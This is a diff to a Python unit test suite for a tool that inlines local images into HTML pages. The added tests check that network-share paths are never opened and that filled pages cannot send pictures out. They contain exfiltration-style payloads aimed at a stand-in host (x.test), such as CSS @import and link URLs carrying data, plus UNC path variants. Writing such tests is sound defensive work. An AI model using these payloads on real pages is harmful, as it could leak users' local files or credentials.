@@ -142,20 +142,42 @@ class VisualImageTests(unittest.TestCase):
 
     def test_local_pictures_are_filled_in(self):
         full, url = str(self.other / "b.png"), (self.other / "b.png").as_uri()
+        pages = ('<img alt="x" src="%s">', "<img src='%s'>", '<p style="background:url(\'%s\')">',
+                 '<p style="background:url(&quot;%s&quot;)">', '<svg><image href="%s"/></svg>', '<style>p{background:url( "%s" )}</style>')
         for name in ("a.png", "./a.png", "a.png?v=2", "shots/my shot.png", "shots/my%20shot.png", full, url):
-            for page in ('<img alt="x" src="%s">', "<img src='%s'>", '<p style="background:url(\'%s\')">'):
+            for page in pages:
                 with self.subTest(name=name, page=page):
-                    self.assertEqual(self.visual(page % name), ("", page % PNG_URL))
+                    self.assertEqual(self.visual(page % name),
+                                     ("", ask_md._LOCAL_ONLY + (page % PNG_URL).replace("&quot;", "")))
         self.assertEqual(self.visual("<img src=a.png><style>p{background:url(a.png)}</style>"),
-                         ("", f"<img src={PNG_URL}><style>p{{background:url({PNG_URL})}}</style>"))
+                         ("", ask_md._LOCAL_ONLY + f"<img src={PNG_URL}><style>p{{background:url({PNG_URL})}}</style>"))
 
     def test_other_sources_stay_and_scripts_still_run(self):
         (self.chat / "notes.txt").write_text("private", encoding="utf-8")
         for page in ('<img src="gone.png">', '<img src="notes.txt">', '<img src="https://example.com/a.png">',
-                     '<img src="//server/share/a.png">', '<img src="file://server/share/a.png">',
-                     f'<img src="{PNG_URL}">', '<script src="https://cdn.jsdelivr.net/a.js"></script>', "<p>a.png</p>"):
+                     '<img src="file://server/share/a.png">', '<img src="file://[">',
+                     f'<img src="{PNG_URL}">', '<script src="https://cdn.jsdelivr.net/a.js"></script>', "<p>a.png</p>",
+                     '<script>i.src="a.png"; new URL("a.png", location)</script>', '<!-- <img src="a.png"> -->',
+                     '<pre>&lt;img src="a.png"&gt; url(a.png)</pre>', '<img alt="src=a.png url(a.png)">'):
             with self.subTest(page=page):
                 self.assertEqual(self.visual(page), ("allow-scripts", page))
+
+    def test_a_network_share_is_never_opened(self):
+        with patch.object(ask_md.os.path, "isfile", return_value=True):
+            for name in ("//host/s/a.png", "\\\\host\\s\\a.png", "\\/host/s/a.png", "/\\host/s/a.png", "%5C/host/s/a.png",
+                         "file://host/s/a.png", "file:///%5C/host/s/a.png", "file:////host/s/a.png"):
+                with self.subTest(name=name):
+                    self.assertNotIn("host", ask_md._image_path(name, "chat").replace("\\", "/").split("chat/")[0])
+
+    def test_a_filled_page_cannot_send_a_picture_out(self):
+        for page in ('<link rel="stylesheet" href="http://x.test/?d=url(a.png)">', '<a href="http://x.test/?d=url(a.png)">x</a>',
+                     '<video poster="http://x.test/?d=url(a.png)">'):
+            with self.subTest(page=page):
+                self.assertEqual(self.visual(page), ("allow-scripts", page))
+        sandbox, page = self.visual('<style>@import "http://x.test/?d=url(a.png)";</style>')
+        self.assertEqual(sandbox, "")
+        self.assertTrue(page.startswith(ask_md._LOCAL_ONLY))
+        self.assertIn("default-src 'none'", ask_md._LOCAL_ONLY)
 
     def test_too_big_pictures_leave_a_note(self):
         with patch.object(ask_md, "MAX_IMAGES", len(PNG) + 40):
